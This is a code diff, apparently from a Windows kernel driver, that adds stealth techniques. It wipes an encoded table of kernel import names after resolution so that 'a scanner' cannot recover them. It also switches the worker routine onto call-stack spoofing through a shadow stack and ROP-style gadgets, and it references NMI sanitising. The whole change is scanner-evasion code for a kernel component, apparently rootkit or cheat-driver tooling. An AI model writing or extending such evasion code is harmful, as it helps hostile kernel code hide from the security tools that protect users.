@@ -2109,7 +2109,10 @@ static bool PostboxResolve(address* IpiGenericCallOut)
 #else
     constexpr uint32_t ImportCount = 20;
 #endif
-    static constexpr EncodedName EncodedNames[] = {
+    // Non-const so the table can be wiped in place after the resolve. Keeping
+    // it in .data avoids the read-only .rdata TLB problem that blocked the
+    // earlier wipe attempt.
+    static EncodedName EncodedNames[] = {
         EncodeName("KeInitializeTimerEx"),
         EncodeName("KeInitializeDpc"),
         EncodeName("KeSetCoalescableTimer"),
@@ -2215,10 +2218,15 @@ static bool PostboxResolve(address* IpiGenericCallOut)
         for (uint32_t j = 0; j < 40; ++j) p[j] = 0;
     }
 
-    // The encoded-name table stays resident for now. Wiping it at runtime requires a
-    // writable .rdata window and a global TLB flush; the first live attempt was
-    // not observable because the lab VM hung, so it is deferred to a clean-VM
-    // test. The loader-side import strip removes the PE descriptor/name strings.
+    // The table lives in writable .data now, so wipe it in place after the
+    // resolve. A scanner no longer gets a 256-try XOR oracle for the resolved
+    // export names; a retry after a failed start still finds the table intact
+    // because this wipe runs only on success.
+    for (uint32_t i = 0; i < ImportCount; ++i)
+    {
+        volatile char* p = EncodedNames[i].Bytes;
+        for (uint32_t j = 0; j < sizeof(EncodedNames[i].Bytes); ++j) p[j] = 0;
+    }
 
     PostboxResolved = true;
     return true;
@@ -3257,6 +3265,14 @@ static void PostboxPollSpoof()
 extern "C" void PostboxWorkRoutine(void*)
 {
     PostboxState* State = PostboxStatePtr;
+#ifdef STACK_SPOOF
+    // The worker runs at PASSIVE_LEVEL and owns the shadow stack. Enable the
+    // per-API wrappers only here; the DPC path keeps its direct calls and can
+    // interrupt this worker without reusing the shadow area.
+    const bool SpoofReady = g_PostboxShadowState && g_PostboxShadowJumpGadget &&
+                            g_PostboxPopRspRetSkip;
+    g_PostboxApiShadow = SpoofReady ? 1 : 0;
+#endif
     if (__atomic_load_n(&PostboxRunning, __ATOMIC_ACQUIRE))
     {
 #ifdef NMI_SANITIZE
@@ -3304,6 +3320,10 @@ extern "C" void PostboxWorkRoutine(void*)
         State->WorkCtx->Work.WorkerRoutine = nullptr;
         State->WorkCtx->Work.Parameter = nullptr;
     }
+#ifdef STACK_SPOOF
+    // Leave the DPC and reaper paths on their direct-call branches.
+    g_PostboxApiShadow = 0;
+#endif
 }
 
 // The poll body. The caller has already attached the worker to MailboxProcess and
